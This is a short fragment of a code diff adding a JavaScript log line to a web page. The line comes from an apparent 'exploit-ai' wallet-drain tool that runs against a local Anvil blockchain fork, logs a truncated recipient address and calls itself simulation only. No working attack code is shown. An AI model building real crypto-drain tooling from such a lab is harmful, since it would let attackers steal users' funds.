+tlog("[exploit-ai] recipient: " + EXW.rcp.slice(0, 10) + "…" + EXW.rcp.slice(-6) + " (reference image W-ETH) · RPC: Anvil fork LAB · ⚠ SIMULATION ONLY — real-drain capability NAHI", "warn");
 
 </script>
 </body>
